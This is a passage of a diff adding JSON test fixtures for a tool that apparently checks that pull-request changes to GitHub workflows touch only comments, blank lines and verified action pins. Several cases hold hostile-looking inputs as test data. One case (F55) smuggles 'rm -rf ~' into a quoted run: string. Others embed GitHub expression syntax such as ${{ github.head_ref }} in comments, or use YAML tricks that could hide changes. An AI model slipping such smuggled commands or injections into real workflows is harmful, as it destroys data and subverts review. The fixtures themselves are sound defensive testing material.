+  {
+   "id": "F28",
+   "title": "an empty answer for the tag",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "",
+     "type": "",
+     "sha": ""
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the pin comment is not a tag: actions/checkout names 'v4.2.2', and GitHub"
+   }
+  },
+  {
+   "id": "F29",
+   "title": "a tag that points at a tree",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "tree",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the tag v4.2.2 in actions/checkout points at a tree, not a commit,"
+   }
+  },
+  {
+   "id": "F30",
+   "title": "a tab inside a comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,0 +1,1 @@\n+#\tnote"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 1 holds a character outside printable ASCII:"
+   }
+  },
+  {
+   "id": "F31",
+   "title": "a carriage return at the end of a changed line",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,1 +1,1 @@\n-# runs the tests\n+# runs the tests\r"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 1 holds a character outside printable ASCII:"
+   }
+  },
+  {
+   "id": "F32",
+   "title": "a tag comment with two words",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2 latest"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not name one plain tag in its comment:"
+   }
+  },
+  {
+   "id": "F33",
+   "title": "a quoted uses: value",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: \"actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\" # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 names an action that is not plain owner/repo[/dir] segments:"
+   }
+  },
+  {
+   "id": "F34",
+   "title": "a SHA in capitals",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not pin a 40-hex commit SHA:"
+   }
+  },
+  {
+   "id": "F35",
+   "title": "a dash with no space before uses:",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      -uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 is not blank, a whole-line comment or a uses: line:"
+   }
+  },
+  {
+   "id": "F36",
+   "title": "the head is not the sha given",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "pull_head": "2222222222222222222222222222222222222222",
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the head of #7 is 22222222, not a1b2c3d4. It moved after you read it, or you read another pull request. No receipt was written; read it again."
+   }
+  },
+  {
+   "id": "F37",
+   "title": "a file list that cannot be read",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "files_fail": true,
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: could not read the changed files of #7, so I cannot say what it touches. No receipt was written."
+   }
+  },
+  {
+   "id": "F38",
+   "title": "a file list answered with nothing at all",
+   "files": [],
+   "files_raw": "",
+   "changed_files": 1,
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: could not read the changed files of #7, so I cannot say what it touches. No receipt was written."
+   }
+  },
+  {
+   "id": "F39",
+   "title": "the head moves while the files and pins are read",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - run: make test\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "pull_head_again": "2222222222222222222222222222222222222222",
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the head of #7 moved while its files were being read (it was a1b2c3d4, it is 22222222). No receipt was written; read it again."
+   }
+  },
+  {
+   "id": "F40",
+   "title": "changed_files is 0",
+   "files": [],
+   "changed_files": 0,
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: GitHub reports no changed file for #7 (changed_files is 0), which is not a diff to read; it may not be computed yet. No receipt was written."
+   }
+  },
+  {
+   "id": "F41",
+   "title": "an empty patch: only the mode changed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": ""
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml changes no line GitHub shows, so what changed is its mode or nothing."
+   }
+  },
+  {
+   "id": "F42",
+   "title": "a workflow path spelled in capitals is still a workflow path",
+   "files": [
+    {
+     "filename": ".GitHub/Workflows/CI.yml",
+     "status": "added",
+     "patch": "@@ -0,0 +1 @@\n+on: pull_request_target"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .GitHub/Workflows/CI.yml is added, not modified."
+   }
+  },
+  {
+   "id": "F43",
+   "title": "a copied workflow file",
+   "files": [
+    {
+     "filename": ".github/workflows/copy.yml",
+     "status": "copied",
+     "previous_filename": ".github/workflows/ci.yml"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/copy.yml (from .github/workflows/ci.yml) is copied, not modified."
+   }
+  },
+  {
+   "id": "F44",
+   "title": "an annotated tag whose tag object names another commit",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "tag",
+     "sha": "cccccccccccccccccccccccccccccccccccccccc"
+    }
+   ],
+   "tag_objects": [
+    {
+     "repo": "actions/checkout",
+     "sha": "cccccccccccccccccccccccccccccccccccccccc",
+     "type": "commit",
+     "obj": "dddddddddddddddddddddddddddddddddddddddd"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the pin comment is not true: actions/checkout is pinned to"
+   }
+  },
+  {
+   "id": "F45",
+   "title": "a file list gh printed in full and then exited 1 for",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,3 +4,4 @@ on:\n permissions:\n   contents: read\n+\n jobs:"
+    }
+   ],
+   "files_exit": 1,
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: could not read the changed files of #7, so I cannot say what it touches. No receipt was written."
+   }
+  },
+  {
+   "id": "F46",
+   "title": "a comment inside a run: | block",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: |\n           make test\n+          # echo hi\n       - run: make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: |\n          make test\n          # echo hi\n      - run: make lint\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 11 at the head has no counterpart in the other file: only blank lines, comments outside a block scalar and the uses: of a step may change; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F47",
+   "title": "${{ in a whole-line comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,4 @@\n name: ci\n+# ${{ github.event.pull_request.title }}\n on:\n jobs:"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 2 holds ${{, the start of a GitHub expression:"
+   }
+  },
+  {
+   "id": "F48",
+   "title": "#! after a heredoc opener inside a run: | block",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: |\n           cat > x.sh <<'EOF'\n+          #!/bin/sh\n           EOF",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: |\n          cat > x.sh <<'EOF'\n          #!/bin/sh\n          EOF\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 11 at the head has no counterpart in the other file: only blank lines, comments outside a block scalar and the uses: of a step may change; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F49",
+   "title": "a comment in a file with a second YAML document",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,4 +1,5 @@\n name: ci\n on: push\n ---\n+# second document\n jobs:",
+     "content": "name: ci\non: push\n---\n# second document\njobs:\n  test:\n    steps:\n      - run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 3 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F50",
+   "title": "a trailing comment that holds ${{ on a pin bump",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # ${{ github.head_ref }}"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 holds ${{, the start of a GitHub expression:"
+   }
+  },
+  {
+   "id": "F51",
+   "title": "a comment and a blank line removed where the hunk reaches no top-level key",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -3,4 +3,2 @@ on:\n   pull_request:\n-# kept for history\n-\n permissions:",
+     "content": "name: ci\non:\n  pull_request:\npermissions:\n  contents: read\njobs:\n  test:\n    steps:\n      - run: make test\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "F52",
+   "title": "a uses: line that changes the action repository",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/cache@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/cache",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not replace a uses: line of the same action at the same indentation:"
+   }
+  },
+  {
+   "id": "F53",
+   "title": "a comment line inside a quoted string over two lines",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,5 +6,6 @@\n jobs:\n   test:\n     steps:\n       - run: \"make test\n+         # not a comment\"\n       - run: make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: \"make test\n         # not a comment\"\n      - run: make lint\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 9 at the base holds a quoted string that does not end on its line; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F54",
+   "title": "a blank line inside a run: | block",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: |\n           make test\n+\n           make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: |\n          make test\n\n          make lint\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 11 at the head has no counterpart in the other file: only blank lines, comments outside a block scalar and the uses: of a step may change; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F55",
+   "title": "a comment inside a double-quoted run: string whose anchor holds a quote",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,5 +6,6 @@\n jobs:\n   test:\n     steps:\n       - run: &a\"b \"echo one\n+          # x\\nrm -rf ~\"\n       - run: make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: &a\"b \"echo one\n          # x\\nrm -rf ~\"\n      - run: make lint\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 9 at the base starts a value with an anchor, an alias, a tag or another YAML indicator; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F56",
+   "title": "a comment after a value quoted on its own line",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,4 @@\n name: \"ci\"\n+# runs on every push\n on: push\n jobs:",
+     "content": "name: \"ci\"\n# runs on every push\non: push\njobs:\n  test:\n    steps:\n      - run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "F57",
+   "title": "a blank line inside a plain value the next line goes on",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,5 +6,6 @@\n jobs:\n   test:\n     steps:\n       - run: echo one\n+\n           two",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: echo one\n\n          two\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 10 at the base is indented past the key of the value before it, so it may go on from that value; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F58",
+   "title": "a blank line removed from a plain value the next line goes on",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,5 @@\n jobs:\n   test:\n     steps:\n       - run: echo one\n-\n           two",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: echo one\n          two\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 11 at the base is indented past the key of the value before it, so it may go on from that value; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F59",
+   "title": "a comment after a plain value, at the end of the file",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,4 +6,5 @@\n jobs:\n   test:\n     steps:\n       - run: echo one\n+        # one line",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: echo one\n        # one line\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "F60",
+   "title": "a blank line between two continuation lines of a plain value",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,4 +1,5 @@\n name: ci for the\n   whole\n+\n   repository\n on: push",
+     "content": "name: ci for the\n  whole\n\n  repository\non: push\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 2 at the base is indented past the key of the value before it, so it may go on from that value; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F61",
+   "title": "a blank line between the second and third lines of a run: value",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: echo a\n           b\n+\n           c",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: echo a\n          b\n\n          c\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 10 at the base is indented past the key of the value before it, so it may go on from that value; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F62",
+   "title": "a comment inside a quoted string whose middle line sits at column 0",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,5 +1,6 @@\n name: ci\n env:\n   A: \"foo\n bar\n+# x\n baz\"",
+     "content": "name: ci\nenv:\n  A: \"foo\nbar\n# x\nbaz\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 3 at the base holds a quoted string that does not end on its line; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F63",
+   "title": "a blank line inside a quoted string whose middle line sits at column 0",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,5 +1,6 @@\n name: ci\n env:\n   A: \"foo\n bar\n+\n baz\"",
+     "content": "name: ci\nenv:\n  A: \"foo\nbar\n\nbaz\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 3 at the base holds a quoted string that does not end on its line; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F64",
+   "title": "a blank line between continuation lines that start with a dash",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: echo a\n           - b\n+\n           - c",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: echo a\n          - b\n\n          - c\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 10 at the base is indented past the key of the value before it, so it may go on from that value; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F65",
+   "title": "a comment inside a document-level quoted string whose middle line reads as a top-level key",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,4 @@\n --- \"foo\n bar: x\n+# c\n baz\"",
+     "content": "--- \"foo\nbar: x\n# c\nbaz\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 1 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "F66",
+   "title": "a blank line inside a document-level single-quoted string whose middle line reads as a top-level key",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,4 @@\n --- 'foo\n bar: x\n+\n baz'",
+     "content": "--- 'foo\nbar: x\n\nbaz'\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 1 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X05",
+   "title": "a comment inside a document-level double-quoted string whose lines read as top-level keys",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,6 +4,7 @@\n bar3: x\n bar4: x\n bar5: x\n+# c\n bar6: x\n bar7: x\n bar8: x",
+     "content": "--- \"foo\nbar1: x\nbar2: x\nbar3: x\nbar4: x\nbar5: x\n# c\nbar6: x\nbar7: x\nbar8: x\nbar9: y\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 1 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X06",
+   "title": "a blank line inside a document-level double-quoted string whose lines read as top-level keys",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,6 +4,7 @@\n bar3: x\n bar4: x\n bar5: x\n+\n bar6: x\n bar7: x\n bar8: x",
+     "content": "--- \"foo\nbar1: x\nbar2: x\nbar3: x\nbar4: x\nbar5: x\n\nbar6: x\nbar7: x\nbar8: x\nbar9: y\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 1 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X07",
+   "title": "a comment inside a document-level single-quoted string whose lines read as top-level keys",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,6 +4,7 @@\n bar3: x\n bar4: x\n bar5: x\n+# c\n bar6: x\n bar7: x\n bar8: x",
+     "content": "--- 'foo\nbar1: x\nbar2: x\nbar3: x\nbar4: x\nbar5: x\n# c\nbar6: x\nbar7: x\nbar8: x\nbar9: y'\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 1 at the base is a YAML document marker or directive; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X09",
+   "title": "a blank line inside a quoted value of a key whose lines read as top-level keys",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -5,6 +5,7 @@\n bar3: x\n bar4: x\n bar5: x\n+\n bar6: x\n bar7: x\n bar8: x",
+     "content": "name: ci\nk: \"foo\nbar1: x\nbar2: x\nbar3: x\nbar4: x\nbar5: x\n\nbar6: x\nbar7: x\nbar8: x\nbar9: y\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 2 at the base holds a quoted string that does not end on its line; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X11",
+   "title": "a comment inside a quoted value of a key whose lines read as top-level keys",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -5,6 +5,7 @@\n bar3: x\n bar4: x\n bar5: x\n+# c\n bar6: x\n bar7: x\n bar8: x",
+     "content": "name: ci\nk: \"foo\nbar1: x\nbar2: x\nbar3: x\nbar4: x\nbar5: x\n# c\nbar6: x\nbar7: x\nbar8: x\nbar9: y\"\n"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 2 at the base holds a quoted string that does not end on its line; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X74",
+   "title": "a uses: line inside a run: | block, changed as if it were a pin",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,5 +6,5 @@\n     steps:\n       - run: |\n           echo start\n-          uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+          uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n           echo done",
+     "content": "name: ci\non: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          echo start\n          uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n          echo done\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: line 9 at the head has no counterpart in the other file: only blank lines, comments outside a block scalar and the uses: of a step may change; I read each file whole before a change counts."
+   }
+  },
+  {
+   "id": "X75",
+   "title": "a uses: line inside a github-script script: | block, changed as if it were a pin",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
